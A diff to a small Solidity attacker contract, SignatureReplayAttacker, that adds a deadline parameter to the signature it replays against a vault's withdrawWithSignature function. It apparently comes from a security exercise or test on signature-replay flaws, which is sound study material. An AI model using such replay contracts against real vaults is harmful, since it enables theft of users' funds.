@@ -2,7 +2,14 @@
 pragma solidity ^0.8.13;
 
 interface ISignatureWithdrawal {
-    function withdrawWithSignature(address payable recipient, uint256 amount, uint8 v, bytes32 r, bytes32 s) external;
+    function withdrawWithSignature(
+        address payable recipient,
+        uint256 amount,
+        uint256 deadline,
+        uint8 v,
+        bytes32 r,
+        bytes32 s
+    ) external;
 }
 
 contract SignatureReplayAttacker {
@@ -12,7 +19,9 @@ contract SignatureReplayAttacker {
         vault = _vault;
     }
 
-    function replay(address payable recipient, uint256 amount, uint8 v, bytes32 r, bytes32 s) external {
-        vault.withdrawWithSignature(recipient, amount, v, r, s);
+    function replay(address payable recipient, uint256 amount, uint256 deadline, uint8 v, bytes32 r, bytes32 s)
+        external
+    {
+        vault.withdrawWithSignature(recipient, amount, deadline, v, r, s);
     }
 }
